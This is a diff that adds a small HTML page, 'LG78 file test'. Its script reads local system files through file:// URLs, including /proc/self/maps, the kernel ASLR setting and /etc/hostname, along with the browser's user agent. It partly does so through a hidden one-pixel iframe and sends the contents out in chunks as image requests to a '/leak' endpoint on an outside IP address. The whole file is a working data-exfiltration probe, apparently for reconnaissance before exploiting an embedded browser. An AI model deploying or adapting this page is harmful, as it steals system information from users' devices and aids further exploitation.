@@ -1,0 +1,57 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>LG78 file test</title></head>
+<body style="margin:0;background:#000;color:#0f0;font-family:monospace">
+<h1>LG78 FILE TEST</h1>
+<pre id="out"></pre>
+<script>
+var BASE = 'http://192.0.2.10:18081';
+function say(s){ var o=document.getElementById('out'); o.appendChild(document.createTextNode(s+'\n')); }
+function send(tag, data){
+  data = String(data || '');
+  say(tag+' len='+data.length);
+  for (var i=0; i<data.length && i<24000; i+=1200) {
+    var img = new Image();
+    img.src = BASE + '/leak?t=' + encodeURIComponent(tag) + '&i=' + i + '&d=' + encodeURIComponent(data.substr(i,1200));
+  }
+  var done = new Image();
+  done.src = BASE + '/leak?t=' + encodeURIComponent(tag) + '&done=1&n=' + data.length;
+}
+function tryXHR(url, tag){
+  try {
+    var x = new XMLHttpRequest();
+    x.open('GET', url, true);
+    try { x.overrideMimeType('text/plain; charset=x-user-defined'); } catch(e) {}
+    x.onreadystatechange = function(){
+      if (x.readyState === 4) {
+        x._done = 1;
+        try {
+          if (x.status === 0 || x.status === 200) send(tag, x.responseText || '');
+          else send(tag + '_status', String(x.status));
+        } catch(e) { send(tag + '_readerr', String(e)); }
+      }
+    };
+    x.onerror = function(){ x._done = 1; send(tag + '_onerror', ''); };
+    x.send(null);
+    setTimeout(function(){ if (!x._done) { x._done = 1; send(tag + '_timeout', ''); } }, 3000);
+  } catch(e) {
+    send(tag + '_err', String(e));
+  }
+}
+send('ua', navigator.userAgent);
+tryXHR('file:///proc/version', 'version');
+tryXHR('file:///proc/sys/kernel/randomize_va_space', 'aslr');
+tryXHR('file:///etc/hostname', 'hostname');
+tryXHR('file:///proc/self/status', 'status');
+tryXHR('file:///proc/self/maps', 'maps');
+try {
+  var f = document.createElement('iframe');
+  f.width = 1; f.height = 1;
+  f.src = 'file:///proc/self/maps';
+  f.onload = function(){
+    try { send('ifr_maps', f.contentDocument.body.innerText); }
+    catch(e) { send('ifr_err', String(e)); }
+  };
+  document.body.appendChild(f);
+} catch(e) { send('ifr_create_err', String(e)); }
+</script>
+</body></html>
